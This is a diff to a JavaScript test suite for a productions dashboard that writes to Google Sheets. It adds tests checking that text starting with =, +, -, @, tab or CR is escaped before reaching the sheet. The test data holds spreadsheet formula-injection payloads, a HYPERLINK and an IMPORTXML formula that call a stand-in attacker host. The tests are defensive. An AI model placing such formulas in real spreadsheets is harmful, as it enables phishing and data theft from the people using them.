@@ -17,6 +17,7 @@ import { OWNER_IDS, SAMPLE_EMAIL, SAMPLE_PASSWORD, OWNER_FAIL_LIMIT } from '../f
 import { ensureSchema, resetSchemaMemo, BACKUP_TABLES, TABLE_WORDS } from '../functions/_lib/pd/schema.mjs';
 import { encryptJson } from '../functions/_lib/pd/core.mjs';
 import { backup, restore } from '../workers/productions-dashboard/src/index.js';
+import { serializeCell } from '../functions/_lib/pd/sheetCell.mjs';
 
 const failures = [];
 let cases = 0;
@@ -42,10 +43,19 @@ const TOKEN_KEY = Buffer.from(new Uint8Array(32).fill(7)).toString('base64url');
 
 /* ------------------------------------------------------------------ stubs */
 
+/** What Sheets does with ONE written cell under valueInputOption=USER_ENTERED: a leading apostrophe makes the cell text (and is not stored); a text still starting = + - @ tab or CR would run as a formula/number, which the stand-in counts in g.formulaCells. */
+function userEntered(g, option, v) {
+  g.inputOptions.add(option);
+  if (typeof v !== 'string') return v;
+  if (option === 'USER_ENTERED' && v.startsWith("'")) return v.slice(1);
+  if (option === 'USER_ENTERED' && /^[=+\-@\t\r]/.test(v)) g.formulaCells.push(v);
+  return v;
+}
+
 /** A Google stand-in: one Work spreadsheet held in memory, plus revoke and Gmail drafts. */
 function fakeGoogle() {
   const g = {
-    calls: [], revoked: [], drafts: [], dropWrites: false,
+    calls: [], revoked: [], drafts: [], dropWrites: false, formulaCells: [], inputOptions: new Set(),
     sheets: {
       WORKSHEETID00000000000000001: {
         title: 'Work test sheet',
@@ -83,12 +93,13 @@ function fakeGoogle() {
       if (!rest) return json({ properties: { title: sheet.title }, sheets: Object.keys(sheet.tabs).map((t) => ({ properties: { title: t } })) });
       if (rest === 'values:batchUpdate') {
         if (!g.dropWrites) {
-          for (const d of JSON.parse(init.body).data) {
+          const sent = JSON.parse(init.body);
+          for (const d of sent.data) {
             const m = d.range.match(/^'(.+)'!([A-Z]+)(\d+)$/);
             const tab = sheet.tabs[m[1].replace(/''/g, "'")];
             const col = m[2].charCodeAt(0) - 65;
             g.cellsWritten = (g.cellsWritten || 0) + 1;
-            tab[Number(m[3]) - 1][col] = d.values[0][0];
+            tab[Number(m[3]) - 1][col] = userEntered(g, sent.valueInputOption, d.values[0][0]);
           }
         }
         return json({});
@@ -97,7 +108,7 @@ function fakeGoogle() {
         const range = decodeURIComponent(u.pathname.split('/values/')[1]);
         const tab = sheet.tabs[range.match(/^'(.+)'!/)[1].replace(/''/g, "'")];
         g.appended = (g.appended || 0) + 1;
-        for (const line of JSON.parse(init.body).values) tab.push(line);
+        for (const line of JSON.parse(init.body).values) tab.push(line.map((v) => userEntered(g, u.searchParams.get('valueInputOption'), v)));
         return json({});
       }
       if (rest === 'values') {
@@ -518,6 +529,21 @@ const realFetch = globalThis.fetch;
     await call(env, '/dashboard/refresh', { method: 'POST', cookie: s.cookie, form: { back: '/dashboard' } });
     const moneyLeft = Number((await env.PRODUCTIONS_DB.prepare("SELECT COUNT(*) AS n FROM row_cache WHERE kind IN ('invoices','receipts','vendors','margin','cash','tracker')").first()).n);
     check('access: Keep money out deletes the money copy and keeps it out', moneyLeft === 0 && /Money is kept out of the dashboard/.test((await call(env, '/dashboard/money', { cookie: s.cookie })).text));
+
+    // Formula injection (security scan, 23 Dec 2026): a stranger's text must never run as a formula in
+    // his sheet. Both write paths use USER_ENTERED, so a text starting = + - @ tab or CR is written
+    // with a leading apostrophe (cell shows as plain text). The stand-in counts any such text that
+    // reaches a cell unescaped in g.formulaCells.
+    const EVIL = '=HYPERLINK("http://evil.example","Click")';
+    check('formula: every write so far used USER_ENTERED and none carried a formula', g.inputOptions.has('USER_ENTERED') && g.formulaCells.length === 0, JSON.stringify(g.formulaCells));
+    await call(env, '/dashboard/note', { method: 'POST', cookie: s.cookie, form: { key: 'org-b', text: EVIL, back: '/dashboard/flow/org-b' } });
+    check('formula: a note starting = is written as text (cell reads back as typed), no formula reached the sheet', pipeline.find((r) => r[0] === 'Org B')[4] === EVIL && g.formulaCells.length === 0, JSON.stringify(g.formulaCells));
+    g.sheets.FORMSHEETID0000000000000000001.tabs['Form responses 1'].push(['11/14/2026', 'Person H', '=IMPORTXML("http://evil.example","//a")', 'h@example.test']);
+    const rowsBeforeEvil = pipeline.length;
+    await call(env, '/dashboard/refresh', { method: 'POST', cookie: s.cookie, form: { back: '/dashboard' } });
+    const evilRow = pipeline.find((r) => String(r[0]).includes('IMPORTXML'));
+    check('formula: a form request whose organization starts = is appended as text, not a formula', pipeline.length === rowsBeforeEvil + 1 && evilRow?.[0] === '=IMPORTXML("http://evil.example","//a")' && g.formulaCells.length === 0, JSON.stringify({ n: pipeline.length - rowsBeforeEvil, f: g.formulaCells }));
+
 
     // Stop using the tracker: deals fall back to the Work sheet's Deals tab; nothing of the tracker is kept.
     await call(env, '/dashboard/source/remove', { method: 'POST', cookie: s.cookie, form: { group: 'tracker' } });
@@ -1573,6 +1599,15 @@ const realFetch = globalThis.fetch;
     && nextSteps({ readable: 'unknown', googleApp: 'set', disconnected: [], named: ['work'], reads: true, writes: true }).join(',') === 'check_again'
     && nextSteps({ readable: 'n/a', googleApp: 'unknown', disconnected: [], named: ['work'], reads: true, writes: true }).join(',') === 'check_again');
   check('dashboard:status: says what is connected and what is not, and whether the tracker is read and written, with no name, address or figure', rep.reads === false && rep.writes === false && rep.disconnected.includes('google') && /reads_tracker=no writes_tracker=no/.test(rep.output) && /site_inquiries=1/.test(rep.output) && !/Org Q|Person Q|@|[$]/.test(rep.lines.join(' ')), rep.lines.join(' | '));
+}
+
+// serializeCell (docs/sheet-writes.md): the one escape every sheet write goes through.
+{
+  for (const t of ['=1+1', '=HYPERLINK("http://evil","Click")', '+1 (901) 555-0100', '-5', '@SUM(A1)', '\t=x', '\r=x']) check('serializeCell: ' + JSON.stringify(t) + ' gets a leading apostrophe', serializeCell(t) === "'" + t, serializeCell(t));
+  for (const t of ['', 'Org A', '2026-12-23', 'a=b', ' =x', "'=x", 'Notes: call Org A']) check('serializeCell: ' + JSON.stringify(t) + ' is left as typed', serializeCell(t) === t, serializeCell(t));
+  check('serializeCell: empty, null, undefined are the empty cell', serializeCell(null) === '' && serializeCell(undefined) === '');
+  check('serializeCell: numbers and booleans pass through as they are', serializeCell(-5) === -5 && serializeCell(true) === true);
+  check('serializeCell: a list starting with a formula is escaped after joining', serializeCell(['=x', 'b']) === "'=x, b");
 }
 
 if (failures.length) {
